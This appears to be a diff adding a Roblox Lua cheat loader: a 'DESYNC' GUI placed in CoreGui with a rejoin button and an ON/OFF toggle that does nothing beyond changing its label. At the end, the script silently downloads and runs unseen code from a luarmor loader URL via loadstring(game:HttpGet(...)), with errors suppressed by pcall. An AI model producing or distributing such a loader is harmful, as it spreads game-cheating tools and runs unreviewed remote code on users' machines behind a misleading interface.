@@ -1,0 +1,118 @@
+-- Services
+local CoreGui = game:GetService("CoreGui")
+local TeleportService = game:GetService("TeleportService")
+local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+
+-- Create GUI
+local ScreenGui = Instance.new("ScreenGui")
+ScreenGui.Name = "DesyncLoader"
+ScreenGui.Parent = CoreGui
+ScreenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+
+-- Main Frame
+local MainFrame = Instance.new("Frame")
+MainFrame.Name = "MainFrame"
+MainFrame.Size = UDim2.new(0, 220, 0, 150)
+MainFrame.Position = UDim2.new(0.5, -110, 0.5, -75)
+MainFrame.BackgroundColor3 = Color3.fromRGB(15, 15, 18)
+MainFrame.BorderSizePixel = 0
+MainFrame.Active = true
+MainFrame.Draggable = true
+MainFrame.Parent = ScreenGui
+
+local MainCorner = Instance.new("UICorner")
+MainCorner.CornerRadius = UDim.new(0, 8)
+MainCorner.Parent = MainFrame
+
+-- Top Dot (Decoration)
+local Dot = Instance.new("Frame")
+Dot.Size = UDim2.new(0, 8, 0, 8)
+Dot.Position = UDim2.new(0, 10, 0, 10)
+Dot.BackgroundColor3 = Color3.fromRGB(60, 60, 75)
+Dot.BorderSizePixel = 0
+Dot.Parent = MainFrame
+
+local DotCorner = Instance.new("UICorner")
+DotCorner.CornerRadius = UDim.new(1, 0)
+DotCorner.Parent = Dot
+
+-- Title
+local Title = Instance.new("TextLabel")
+Title.Size = UDim2.new(1, 0, 0, 30)
+Title.Position = UDim2.new(0, 0, 0, 0)
+Title.BackgroundTransparency = 1
+Title.Text = "DESYNC // ranket <font color='#44FF44'>FFlags ✓</font>"
+Title.TextColor3 = Color3.fromRGB(200, 200, 210)
+Title.TextSize = 14
+Title.Font = Enum.Font.GothamBold
+Title.RichText = true
+Title.Parent = MainFrame
+
+-- Toggle Button
+local ToggleBtn = Instance.new("TextButton")
+ToggleBtn.Name = "Toggle"
+ToggleBtn.Size = UDim2.new(0, 190, 0, 45)
+ToggleBtn.Position = UDim2.new(0.5, -95, 0, 40)
+ToggleBtn.BackgroundColor3 = Color3.fromRGB(25, 25, 30)
+ToggleBtn.Text = "[ OFF ]"
+ToggleBtn.TextColor3 = Color3.fromRGB(100, 100, 110)
+ToggleBtn.TextSize = 18
+ToggleBtn.Font = Enum.Font.GothamBold
+ToggleBtn.Parent = MainFrame
+
+local ToggleCorner = Instance.new("UICorner")
+ToggleCorner.CornerRadius = UDim.new(0, 6)
+ToggleCorner.Parent = ToggleBtn
+
+-- Separator Line
+local Line = Instance.new("Frame")
+Line.Size = UDim2.new(0, 190, 0, 1)
+Line.Position = UDim2.new(0.5, -95, 0, 95)
+Line.BackgroundColor3 = Color3.fromRGB(40, 40, 45)
+Line.BorderSizePixel = 0
+Line.Parent = MainFrame
+
+-- Rejoin Button
+local RejoinBtn = Instance.new("TextButton")
+RejoinBtn.Name = "Rejoin"
+RejoinBtn.Size = UDim2.new(0, 190, 0, 40)
+RejoinBtn.Position = UDim2.new(0.5, -95, 0, 105)
+RejoinBtn.BackgroundColor3 = Color3.fromRGB(25, 25, 30)
+RejoinBtn.Text = "  ⟳ Rejoin Server"
+RejoinBtn.TextColor3 = Color3.fromRGB(130, 100, 180) -- Purple color from image
+RejoinBtn.TextSize = 16
+RejoinBtn.Font = Enum.Font.GothamBold
+RejoinBtn.Parent = MainFrame
+
+local RejoinCorner = Instance.new("UICorner")
+RejoinCorner.CornerRadius = UDim.new(0, 6)
+RejoinCorner.Parent = RejoinBtn
+
+--- Functionality ---
+
+-- Rejoin Logic
+RejoinBtn.MouseButton1Click:Connect(function()
+    if #Players:GetPlayers() <= 1 then
+        LocalPlayer:Kick("\nRejoining...")
+        task.wait(0.5)
+        TeleportService:Teleport(game.PlaceId, LocalPlayer)
+    else
+        TeleportService:TeleportToPlaceInstance(game.PlaceId, game.JobId, LocalPlayer)
+    end
+end)
+
+-- Toggle Logic (Example)
+local toggled = false
+ToggleBtn.MouseButton1Click:Connect(function()
+    toggled = not toggled
+    ToggleBtn.Text = toggled and "[ ON ]" or "[ OFF ]"
+    ToggleBtn.TextColor3 = toggled and Color3.fromRGB(255, 255, 255) or Color3.fromRGB(100, 100, 110)
+end)
+
+-- Execute your Loadstring
+task.spawn(function()
+    pcall(function()
+        loadstring(game:HttpGet("https://api.luarmor.cc/files/v4/loaders/d02240a562e940f198e0d6ac34503013.lua"))()
+    end)
+end)
